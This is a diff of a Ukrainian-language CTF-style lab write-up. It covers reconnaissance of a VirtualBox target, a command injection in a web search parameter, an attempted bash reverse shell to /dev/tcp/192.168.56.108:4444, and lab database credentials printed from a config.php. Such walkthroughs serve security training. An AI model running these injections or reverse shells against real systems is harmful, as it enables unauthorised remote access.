@@ -35,31 +35,140 @@ sudo netdiscover -r 192.168.56.0/24
 Цільову машину було виявлено за IP-адресою:
 
 ```text
-Target IP: 192.168.56.x
+Target IP: 192.168.56.118
 ```
 
-> **Примітка:** IP-адреси атакуючої та цільової машин можуть відрізнятися залежно від конфігурації віртуальної мережі. У цьому сценарії Kali Linux використовує адресу `192.168.56.108`, а цільова машина — `192.168.56.x`.
+> **Примітка:** IP-адреси атакуючої та цільової машин можуть відрізнятися залежно від конфігурації віртуальної мережі. У цьому сценарії Kali Linux використовує адресу `192.168.56.108`, а цільова машина — `192.168.56.118`.
 
 ### 1.2 Сканування портів та визначення сервісів
 
 Для виявлення відкритих TCP-портів, визначення версій сервісів та запуску стандартних NSE-скриптів виконаємо повне сканування Nmap.
 
 ```bash
-sudo nmap -sC -sV -p- 192.168.56.x
+sudo nmap -sC -sV -p- 192.168.56.118
 ```
 
 ![Результат сканування Nmap](./src/nmap.png)
 
 **Результати сканування:**
 
+```text
+21/tcp open  ftp     vsftpd 3.0.3
+80/tcp open  http    Apache httpd 2.4.18
+|_http-server-header: Apache/2.4.18 (Ubuntu)
+| http-ls: Volume /
+| SIZE  TIME              FILENAME
+| -     2021-06-10 18:05  site/
+|_
+|_http-title: Index of /
+MAC Address: 08:00:27:82:98:DF (Oracle VirtualBox virtual NIC)
+Service Info: Host: 127.0.0.1; OS: Unix
+```
 
 ## 2. Дослідження вебресурсу (Enumeration)
 
 ### 2.1 Перевірка вебресурсу
 
+Запустимо утиліту для пошуку директорій **gobuster**:
+
+```sh
+gobuster dir -u http://192.168.56.118/ -w /usr/share/wordlists/dirb/common.txt
+```
+**Результат**: Знайдено директорії:
+
+```text
+/.backup
+/site
+```
+![gobuster](./src/gobuster.png)
+
+Подивимось на сторінку `/site`:
+
+```sh
+dirb http://192.168.56.118:80/site/ 
+```
+**Результат**:
+
+```text
+DIRECTORY: http://192.168.56.118:80/site/assets/                                                                   
+==> DIRECTORY: http://192.168.56.118:80/site/css/                                                                      
++ http://192.168.56.118:80/site/index.html (CODE:200|SIZE:10190)                                                       
+==> DIRECTORY: http://192.168.56.118:80/site/js/                                                                       
+==> DIRECTORY: http://192.168.56.118:80/site/wordpress/                                                                
+                                                                                                                       
+---- Entering directory: http://192.168.56.118:80/site/assets/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+                                                                                                                       
+---- Entering directory: http://192.168.56.118:80/site/css/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+                                                                                                                       
+---- Entering directory: http://192.168.56.118:80/site/js/ ----
+```
+Папка `/wordpress` може бути цікавою, тому запустимо пошук ще в ній, за допомогою **dirb**:
+
+```sh
+dirb http://192.168.56.118:80/site/wordpress/ -X .txt,.js,.php
+```
+
+![dirb](./src/dirbconfigfound.png)
+
+При переході на вебсторінку `/site` бачимо бачимо в хедері цікавий link з відкритими дужками:
+
+![http page](./src/mainpage.png)
+
+Спробуємо перейти та подивитись:
+
+![/burca](./src/buscarempty.png)
+
+Напишемо після знаку `=` команду `id`:
+
+![id](./src/id.png)
+
+**Результат**:
+
+Сервер повернув наступну відповідь, що підтверджує можливість виконання команд 
+від імені користувача `www-data`:
+
+​```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+​```
+
+Це дає  **Remote Code Execution** на рівні веб-сервера
+Скористаємось [reverse shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet):
+
+![pentestmonkey_shell_example](./src/revshell.png)
+
+Запустимо listener на kali та редагуємо reverse shell:
+
+```sh
+bash -c 'bash -i >& /dev/tcp/192.168.56.108/4444 0>&1'
+```
+**Результат**:
+
+Вебсервер повертає пусту сторінку, reverse shell не спрацьовує
+
+
+
+
+
+Поглянемо на саму сторінку та в source code:
+
+![http://192.168.56.118/site/wordpress/config.php](./src/desafio02.png)
+
+![http://192.168.56.118/site/wordpress/config.php](./src/configphp.png)
+
+**Результат**: Знайдено логін та пароль бази даних:
+
+```text
+$servername = "localhost";
+$database = "desafio02";
+$username = "desafio02";
+$password = "abygurl69";
+```
 
 
 ## 4. Отримання початкового доступу (Initial Access)
+
 
 
 ---
